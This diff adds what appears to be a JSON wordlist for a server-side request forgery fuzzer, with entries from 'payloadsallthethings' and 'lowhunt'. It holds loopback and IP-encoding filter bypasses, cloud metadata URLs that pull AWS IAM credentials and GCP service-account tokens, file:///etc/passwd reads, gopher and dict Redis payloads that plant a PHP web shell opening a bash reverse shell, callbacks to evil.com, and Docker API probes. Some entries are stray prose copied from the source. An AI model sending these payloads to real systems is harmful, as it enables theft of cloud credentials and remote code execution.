@@ -1,0 +1,1037 @@
+[
+ {
+  "payload": "http://[::1]:80/",
+  "expect": "callback",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "gopher://127.0.0.1:6379/_INFO",
+  "expect": "callback",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "http://127.0.0.1:22/",
+  "expect": "callback",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://localhost:80",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://localhost:22",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "https://localhost:443",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.0.0.1:80",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.0.0.1:22",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "https://127.0.0.1:443",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0.0.0.0:80",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0.0.0.0:22",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "https://0.0.0.0:443",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://[::]:80/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://[0000::1]:80/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://[0:0:0:0:0:ffff:127.0.0.1]",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://[::ffff:127.0.0.1]",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "NIP.IO maps <anything>.<IP Address>.nip.io to the corresponding <IP Address>, even 127.0.0.1.nip.io maps to 127.0.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.127.127.127",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.0.1.3",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.0.0.0",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://2130706433/ = http://127.0.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://3232235521/ = http://192.168.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://3232235777/ = http://192.168.1.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://2852039166/ = http://169.254.169.254",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0177.0.0.1/ = http://127.0.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://o177.0.0.1/ = http://127.0.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0o177.0.0.1/ = http://127.0.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://q177.0.0.1/ = http://127.0.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0x7f000001 = http://127.0.0.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0xc0a80101 = http://192.168.1.1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0xa9fea9fe = http://169.254.169.254",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.0.0.1/%61dmin",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.0.0.1/%2561dmin",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://ⓔⓧⓐⓜⓟⓛⓔ.ⓒⓞⓜ = example.com",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://ip6-localhost = ::1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://ip6-loopback = ::1",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "https://307.r3dir.me/--to/?url=http://localhost",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "https://62epax5fhvj3zzmzigyoe5ipkbn7fysllvges3a.302.r3dir.me",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "Address: 169.254.169.254",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.1.1.1:80\\@127.2.2.2:80/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.1.1.1:80\\@@127.2.2.2:80/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.1.1.1:80:\\@@127.2.2.2:80/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.1.1.1:80#\\@127.2.2.2:80/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http:127.0.0.1/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "echo var_dump(filter_var(\"http://test???test.com\", FILTER_VALIDATE_URL));",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "echo var_dump(filter_var(\"0://evil.com;google.com\", FILTER_VALIDATE_URL));",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "jar:scheme://domain/path!/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "jar:http://127.0.0.1!/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "jar:https://127.0.0.1!/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "jar:ftp://127.0.0.1!/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "file:///etc/passwd",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "file://\\/\\/etc/passwd",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ssrf.php?url=http://127.0.0.1:22",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ssrf.php?url=http://127.0.0.1:80",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ssrf.php?url=http://127.0.0.1:443",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "dict://<user>;<auth>@<host>:<port>/d:<word>:<database>:<n>",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ssrf.php?url=dict://attacker:11111/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ssrf.php?url=sftp://evil.com:11111/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ssrf.php?url=tftp://evil.com:12346/TESTUDPPACKET",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ssrf.php?url=ldap://localhost:11211/%0astats%0aquit",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ssrf.php?url=netdoc:///etc/passwd",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "gopher://[host]:[port]/[type][selector]",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "gopher://localhost:25/_MAIL%20FROM:<attacker@example.com>%0D%0A",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "https://example.com/ssrf.php?url=http://brutelogic.com.br/poc.svg",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "dict://127.0.0.1:6379/CONFIG%20SET%20dir%20/var/www/html",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "dict://127.0.0.1:6379/CONFIG%20SET%20dbfilename%20file.php",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "dict://127.0.0.1:6379/SAVE",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "gopher://127.0.0.1:6379/_config%20set%20dir%20%2Fvar%2Fwww%2Fhtml",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "gopher://127.0.0.1:6379/_config%20set%20dbfilename%20reverse.php",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "gopher://127.0.0.1:6379/_set%20payload%20%22%3C%3Fphp%20shell_exec%28%27bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2FREMOTE_IP%2FREMOTE_PORT%200%3E%261%27%29%3B%3F%3E%22",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "gopher://127.0.0.1:6379/_save",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "header('Location: gopher://0:25/_'.$payload);",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "gopher://localhost:8000/_%00%1A%00%00%0A%00UWSGI_FILE%0C%00/tmp/test.py",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "gopher://127.0.0.1:10050/_system.run%5B%28id%29%3Bsleep%202s%5D",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://instance-data",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254.nip.io/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "Static:http://nicob.net/redir6a",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "Dynamic:http://nicob.net/redir-http-169.254.169.254:80-",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://425.510.425.510 Dotted decimal with overflow",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://2852039166 Dotless decimal",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://7147006462 Dotless decimal with overflow",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0xA9.0xFE.0xA9.0xFE Dotted hexadecimal",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0xA9FEA9FE Dotless hexadecimal",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0x41414141A9FEA9FE Dotless hexadecimal with overflow",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0251.0376.0251.0376 Dotted octal",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0251.00376.000251.0000376 Dotted octal with padding",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://0251.254.169.254 Mixed encoding (dotted octal + dotted decimal)",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://[::ffff:a9fe:a9fe] IPV6 Compressed",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://[0:0:0:0:0:ffff:a9fe:a9fe] IPV6 Expanded",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://[0:0:0:0:0:ffff:169.254.169.254] IPV6/IPV4",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://[fd00:ec2::254] IPV6",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/[ROLE NAME]",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/user-data",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/ami-id",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/reservation-id",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/hostname",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/public-keys/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/public-keys/0/openssh-key",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/public-keys/[ID]/openssh-key",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/dynamic/instance-identity/document",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/aws-elasticbeanorastalk-ec2-role",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://localhost:9001/2018-06-01/runtime/invocation/next",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://${AWS_LAMBDA_RUNTIME_API}/2018-06-01/runtime/invocation/next",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/computeMetadata/v1/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata.google.internal/computeMetadata/v1/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata/computeMetadata/v1/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata.google.internal/computeMetadata/v1/instance/hostname",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata.google.internal/computeMetadata/v1/instance/id",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata.google.internal/computeMetadata/v1/project/project-id",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata.google.internal/computeMetadata/v1/instance/disks/?recursive=true",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata.google.internal/computeMetadata/v1beta1/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata.google.internal/computeMetadata/v1beta1/?recursive=true",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token?alt=json",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"scope\": \"https://www.googleapis.com/auth/compute https://www.googleapis.com/auth/logging.write https://www.googleapis.com/auth/devstorage.read_write https://www.googleapis.com/auth/monitoring\",",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/v1.json",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/v1/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/v1/id",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/v1/user-data",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/v1/hostname",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/v1/region",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/v1/interfaces/public/0/ipv6/address",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/v1/maintenance",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/instance?api-version=2017-04-02",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/metadata/instance/network/interface/0/ipv4/ipAddress/0/publicIpAddress?api-version=2017-04-02&format=text",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/openstack",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/2009-04-04/meta-data/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://192.0.0.192/latest/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://192.0.0.192/latest/user-data/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://192.0.0.192/latest/meta-data/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://192.0.0.192/latest/attributes/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://100.100.100.200/latest/meta-data/",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://100.100.100.200/latest/meta-data/instance-id",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://100.100.100.200/latest/meta-data/image-id",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/hetzner/v1/metadata",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/hetzner/v1/metadata/hostname",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/hetzner/v1/metadata/instance-id",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/hetzner/v1/metadata/public-ipv4",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/hetzner/v1/metadata/private-networks",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/hetzner/v1/metadata/availability-zone",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://169.254.169.254/hetzner/v1/metadata/region",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "http://127.0.0.1:2375/v1.24/containers/json",
+  "expect": "callback",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
